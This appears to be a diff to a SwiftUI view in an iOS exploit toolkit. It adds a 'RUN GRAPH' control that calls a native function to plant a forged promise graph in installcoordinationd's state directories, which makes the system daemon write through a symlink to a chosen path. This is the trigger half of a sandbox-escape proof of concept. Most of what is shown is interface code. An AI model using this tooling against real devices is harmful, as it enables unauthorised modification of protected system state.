@@ -3,24 +3,49 @@ import Darwin
 
 /// Own tab for the InstallCoordination escape.
 ///
-/// The class-13 traversal does not hand out one broad root but a scope per
-/// state directory, so a bookmark-style "browse the tree" flow is the wrong
-/// shape for it. This tab takes an explicit target instead: the user types the
-/// plist (or any file/directory inside the installcoordinationd system group),
-/// hits OPEN, and the scope for exactly that path is requested. What opens is
-/// the normal viewer — a plist lands in `SosliFileInspectorView`, which links
-/// to the editor, so editing works the same way as from the browser.
+/// Two separate things live here on purpose, because they carry two separate
+/// risks:
 ///
-/// Nothing is granted until OPEN is pressed: the query is a privilege request,
-/// not a navigation step.
+/// 1. **TARGET PLIST / OPEN** — the class-13 traversal hands out a scope per
+///    state directory, so a bookmark-style "browse the tree" flow is the wrong
+///    shape. You type the plist (or any file inside the installcoordinationd
+///    system group), press OPEN, the scope for exactly that path is requested
+///    and the normal viewer opens it — a plist lands in
+///    `SosliFileInspectorView`, which links to the editor.
+///
+/// 2. **RUN GRAPH** — the second half of the PoC: a forged promise graph is
+///    written into `PromiseStaging`, `DataPromises` and `Coordinators`, and
+///    `installcoordinationd` materializes it. This modifies daemon state, so it
+///    sits in its own section, needs an explicit confirmation, backs up what it
+///    replaces, and prints a step-by-step log.
 struct InstallCoordTabView: View {
     @ObservedObject var engine: SosliEngine
 
+    // Scope / viewer half
     @State private var targetPath: String = InstallCoordPrimitive.root
     @State private var openedPath: String?
     @State private var status: String?
     @State private var statusIsError = false
     @State private var opening = false
+
+    // Trigger half
+    @State private var relativePath: String = "en.lproj/InfoPlist.strings"
+    @State private var payloadText: String = InstallCoordTabView.defaultPayload
+    @State private var useBackup = true
+    @State private var confirmRun = false
+    @State private var running = false
+    @State private var triggerLog: String = ""
+    @State private var showLog = false
+    @State private var triggerResult: String?
+
+    private static let defaultPayload = """
+    <?xml version="1.0" encoding="UTF-8"?>
+    <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" \
+    "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+    <plist version="1.0">
+    <dict/>
+    </plist>
+    """
 
     /// Quick fill targets — the directories the PoC documents.
     private var presets: [String] {
@@ -30,27 +55,26 @@ struct InstallCoordTabView: View {
     }
 
     var body: some View {
-        VStack(spacing: 0) {
-            header
-            if let status {
-                Text(status)
-                    .font(.system(size: 9, design: .monospaced))
-                    .foregroundColor(statusIsError ? .orange : .green.opacity(0.8))
-                    .frame(maxWidth: .infinity, alignment: .leading)
-                    .padding(.horizontal, 16).padding(.vertical, 6)
-                    .background(Color.white.opacity(0.03))
+        ScrollView {
+            VStack(spacing: 18) {
+                targetSection
+                triggerSection
+                scopeInfo
             }
-            presetsList
+            .padding(.horizontal, 16)
+            .padding(.top, 10)
+            .padding(.bottom, 24)
         }
         .background(Color.black.ignoresSafeArea())
         .navigationDestination(item: $openedPath) { path in
             openedDestination(for: path)
         }
+        .sheet(isPresented: $showLog) { logSheet }
     }
 
-    // MARK: - Pieces
+    // MARK: - Scope half
 
-    private var header: some View {
+    private var targetSection: some View {
         VStack(alignment: .leading, spacing: 10) {
             Text("TARGET PLIST")
                 .font(.system(size: 9, weight: .semibold, design: .monospaced))
@@ -83,60 +107,166 @@ struct InstallCoordTabView: View {
             }
             .disabled(opening || targetPath.trimmingCharacters(in: .whitespaces).isEmpty)
             .opacity(opening ? 0.6 : 1)
-        }
-        .padding(.horizontal, 16)
-        .padding(.top, 8)
-        .padding(.bottom, 14)
-    }
 
-    private var presetsList: some View {
-        List {
-            Section(header: Text("STATE DIRECTORIES")
-                .font(.system(size: 10, weight: .medium, design: .monospaced))
-                .foregroundColor(.gray)) {
+            if let status {
+                Text(status)
+                    .font(.system(size: 9, design: .monospaced))
+                    .foregroundColor(statusIsError ? .orange : .green.opacity(0.8))
+                    .frame(maxWidth: .infinity, alignment: .leading)
+            }
+
+            VStack(spacing: 6) {
                 ForEach(presets, id: \.self) { path in
                     Button {
                         targetPath = path
                     } label: {
-                        HStack(spacing: 14) {
+                        HStack(spacing: 10) {
                             Image(systemName: "folder.badge.gearshape")
-                                .font(.system(size: 13, weight: .ultraLight))
-                                .foregroundColor(.white)
-                            VStack(alignment: .leading, spacing: 2) {
-                                Text((path as NSString).lastPathComponent)
-                                    .font(.system(size: 14, weight: .light, design: .serif))
-                                    .foregroundColor(.white)
-                                Text(path)
-                                    .font(.system(size: 9, design: .monospaced))
-                                    .foregroundColor(.gray)
-                                    .lineLimit(1)
-                                    .truncationMode(.head)
-                            }
+                                .font(.system(size: 11, weight: .ultraLight))
+                                .foregroundColor(.white.opacity(0.7))
+                            Text((path as NSString).lastPathComponent)
+                                .font(.system(size: 11, design: .monospaced))
+                                .foregroundColor(.white.opacity(0.7))
                             Spacer()
                         }
-                        .padding(.vertical, 3)
-                        .listRowBackground(Color(red: 0.05, green: 0.05, blue: 0.07))
+                        .contentShape(Rectangle())
+                    }
+                    .buttonStyle(.plain)
+                }
+            }
+            .padding(12)
+            .background(Color.white.opacity(0.02))
+            .overlay(RoundedRectangle(cornerRadius: 1)
+                .stroke(Color.white.opacity(0.04), lineWidth: 0.5))
+        }
+    }
+
+    // MARK: - Trigger half
+
+    private var triggerSection: some View {
+        VStack(alignment: .leading, spacing: 10) {
+            Text("RUN GRAPH (SECOND HALF)")
+                .font(.system(size: 9, weight: .semibold, design: .monospaced))
+                .foregroundColor(.gray).tracking(2)
+
+            Text("Writes a forged promise graph into the daemon's state directories. installcoordinationd then materializes it and follows the final symlink at <bundle>/<relative path>.")
+                .font(.system(size: 9, design: .monospaced))
+                .foregroundColor(.gray.opacity(0.8))
+
+            TextField("en.lproj/InfoPlist.strings", text: $relativePath)
+                .font(.system(size: 11, design: .monospaced))
+                .foregroundColor(.white)
+                .tint(.white)
+                .textInputAutocapitalization(.never)
+                .autocorrectionDisabled()
+                .padding(10)
+                .background(Color.white.opacity(0.02))
+                .overlay(RoundedRectangle(cornerRadius: 1)
+                    .stroke(Color.white.opacity(0.08), lineWidth: 0.5))
+
+            TextEditor(text: $payloadText)
+                .font(.system(size: 10, design: .monospaced))
+                .foregroundColor(.white)
+                .tint(.white)
+                .scrollContentBackground(.hidden)
+                .background(Color(red: 0.03, green: 0.03, blue: 0.05))
+                .frame(height: 110)
+                .textInputAutocapitalization(.never)
+                .autocorrectionDisabled()
+
+            Toggle(isOn: $useBackup) {
+                Text("Back up state files before replacing")
+                    .font(.system(size: 11, design: .monospaced))
+                    .foregroundColor(.white.opacity(0.7))
+            }
+            .tint(.white)
+
+            Button(action: { confirmRun = true }) {
+                HStack(spacing: 10) {
+                    if running {
+                        ProgressView().tint(.orange).scaleEffect(0.8)
+                    } else {
+                        Text("RUN GRAPH")
+                            .font(.system(size: 12, weight: .medium, design: .monospaced))
+                            .tracking(2)
                     }
                 }
+                .foregroundColor(.orange)
+                .frame(maxWidth: .infinity).padding(.vertical, 14)
+                .background(Color.orange.opacity(0.05))
+                .overlay(RoundedRectangle(cornerRadius: 1)
+                    .stroke(Color.orange.opacity(0.3), lineWidth: 0.5))
+            }
+            .disabled(running)
+            .confirmationDialog("Write state into installcoordinationd?",
+                                isPresented: $confirmRun,
+                                titleVisibility: .visible) {
+                Button("Run graph", role: .destructive) { runTrigger() }
+                Button("Cancel", role: .cancel) {}
+            } message: {
+                Text("This copies files into PromiseStaging, DataPromises and Coordinators. The daemon may then write to the path you entered.")
             }
 
-            Section(header: Text("SCOPE")
-                .font(.system(size: 10, weight: .medium, design: .monospaced))
-                .foregroundColor(.gray)) {
-                VStack(alignment: .leading, spacing: 6) {
-                    Text("class 13 · systemgroup.com.apple.installcoordinationd")
-                    Text("part 3 (Library/Caches) → ../InstallCoordination/<part>")
-                    Text("Only paths below \(InstallCoordPrimitive.root) are granted.")
-                        .foregroundColor(.gray.opacity(0.7))
-                }
-                .font(.system(size: 9, design: .monospaced))
-                .foregroundColor(.gray)
-                .padding(.vertical, 4)
-                .listRowBackground(Color(red: 0.05, green: 0.05, blue: 0.07))
+            if let triggerResult {
+                Text(triggerResult)
+                    .font(.system(size: 9, design: .monospaced))
+                    .foregroundColor(.white.opacity(0.7))
+                    .frame(maxWidth: .infinity, alignment: .leading)
+            }
+
+            if !triggerLog.isEmpty {
+                Button("SHOW LOG") { showLog = true }
+                    .font(.system(size: 11, design: .monospaced))
+                    .foregroundColor(.white.opacity(0.7))
+                    .frame(maxWidth: .infinity).padding(.vertical, 10)
+                    .background(Color.white.opacity(0.02))
+                    .overlay(RoundedRectangle(cornerRadius: 1)
+                        .stroke(Color.white.opacity(0.06), lineWidth: 0.5))
             }
         }
-        .listStyle(.insetGrouped)
-        .scrollContentBackground(.hidden)
+        .padding(14)
+        .background(Color.white.opacity(0.02))
+        .overlay(RoundedRectangle(cornerRadius: 1)
+            .stroke(Color.white.opacity(0.04), lineWidth: 0.5))
+    }
+
+    private var scopeInfo: some View {
+        VStack(alignment: .leading, spacing: 6) {
+            Text("SCOPE")
+                .font(.system(size: 9, weight: .semibold, design: .monospaced))
+                .foregroundColor(.gray).tracking(2)
+            Text("class 13 · systemgroup.com.apple.installcoordinationd")
+            Text("part 3 (Library/Caches) → ../InstallCoordination/<part>")
+            Text("Only paths below \(InstallCoordPrimitive.root) are granted.")
+                .foregroundColor(.gray.opacity(0.7))
+        }
+        .font(.system(size: 9, design: .monospaced))
+        .foregroundColor(.gray)
+        .frame(maxWidth: .infinity, alignment: .leading)
+    }
+
+    private var logSheet: some View {
+        NavigationStack {
+            ScrollView {
+                Text(triggerLog)
+                    .font(.system(size: 10, design: .monospaced))
+                    .foregroundColor(.white.opacity(0.8))
+                    .frame(maxWidth: .infinity, alignment: .leading)
+                    .padding(14)
+                    .textSelection(.enabled)
+            }
+            .background(Color.black.ignoresSafeArea())
+            .navigationTitle("GRAPH LOG")
+            .navigationBarTitleDisplayMode(.inline)
+            .toolbar {
+                ToolbarItem(placement: .topBarTrailing) {
+                    Button("CLOSE") { showLog = false }
+                        .font(.system(size: 11, design: .monospaced))
+                        .foregroundColor(.white.opacity(0.7))
+                }
+            }
+        }
+        .preferredColorScheme(.dark)
     }
 
     @ViewBuilder
@@ -151,8 +281,8 @@ struct InstallCoordTabView: View {
     // MARK: - Actions
 
     /// Requests the scope for exactly the typed path, then opens it in the
-    /// matching viewer. Uses the normal routing path, so the module that owns
-    /// the path is the one asked — no second, parallel implementation.
+    /// matching viewer. Goes through normal routing, so the module that owns the
+    /// path is the one asked — no second, parallel implementation.
     private func open() {
         let typed = targetPath.trimmingCharacters(in: .whitespacesAndNewlines)
         guard typed.hasPrefix("/") else {
@@ -179,12 +309,11 @@ struct InstallCoordTabView: View {
 
             var detail = ""
             if exploit.name == "installcoord" {
-                let raw = installcoord_status()
-                detail = raw.map { String(cString: $0) } ?? ""
-                free(raw)
+                detail = InstallCoordTabView.consumeStatus()
             }
 
             let access = SosliAccess.probe(path: path)
+            let probeErrno = errno
             DispatchQueue.main.async {
                 opening = false
                 guard handle >= 0 else {
@@ -193,7 +322,7 @@ struct InstallCoordTabView: View {
                     return
                 }
                 guard access != .none else {
-                    status = "Scope active (handle \(handle)), but the path does not exist: \(SosliEngine.errnoName(errno))"
+                    status = "Scope active (handle \(handle)), but the path is not accessible: \(SosliEngine.errnoName(probeErrno))"
                     statusIsError = true
                     return
                 }
@@ -202,6 +331,84 @@ struct InstallCoordTabView: View {
                 openedPath = path
             }
         }
+    }
+
+    private func runTrigger() {
+        let relative = relativePath.trimmingCharacters(in: .whitespacesAndNewlines)
+        let payload = Data(payloadText.utf8)
+
+        running = true
+        triggerResult = nil
+        UIImpactFeedbackGenerator(style: .heavy).impactOccurred()
+
+        let backupRoot: String? = useBackup
+            ? (NSHomeDirectory() as NSString).appendingPathComponent(
+                "Library/Caches/installcoord-backups/" + Self.stamp())
+            : nil
+
+        DispatchQueue.global(qos: .userInitiated).async {
+            var logPointer: UnsafeMutablePointer<CChar>?
+            var touched = false
+
+            let delivered: Int32 = relative.withCString { relativeCString in
+                Self.withOptionalCString(backupRoot) { backupCString in
+                    payload.withUnsafeBytes { raw in
+                        installcoord_run_trigger(
+                            relativeCString,
+                            raw.baseAddress,
+                            raw.count,
+                            backupCString,
+                            &logPointer,
+                            &touched)
+                    }
+                }
+            }
+
+            var logText = ""
+            if let pointer = logPointer {
+                logText = String(cString: pointer)
+                installcoord_free_log(pointer)
+            }
+
+            DispatchQueue.main.async {
+                running = false
+                triggerLog = logText
+                if !logText.isEmpty { showLog = true }
+
+                if delivered == 1 {
+                    triggerResult = "Graph delivered — daemon state modified."
+                } else if touched {
+                    triggerResult = "Commit failed and was rolled back. See log."
+                } else {
+                    triggerResult = "Nothing was written to daemon state. See log."
+                }
+                if let backupRoot {
+                    triggerResult? += "\nBackups: \(backupRoot)"
+                }
+            }
+        }
+    }
+
+    // MARK: - Helpers
+
+    private static func consumeStatus() -> String {
+        guard let raw = installcoord_status() else { return "" }
+        defer { free(raw) }
+        return String(cString: raw)
+    }
+
+    private static func stamp() -> String {
+        let formatter = DateFormatter()
+        formatter.dateFormat = "yyyyMMdd-HHmmss"
+        return formatter.string(from: Date())
+    }
+
+    /// Runs `body` with a C string, or with NULL when there is no value.
+    private static func withOptionalCString<Result>(
+        _ value: String?,
+        _ body: (UnsafePointer<CChar>?) -> Result) -> Result {
+        guard let value else { return body(nil) }
+        return value.withCString { body($0) }
     }
 
     private func isDirectory(_ path: String) -> Bool {
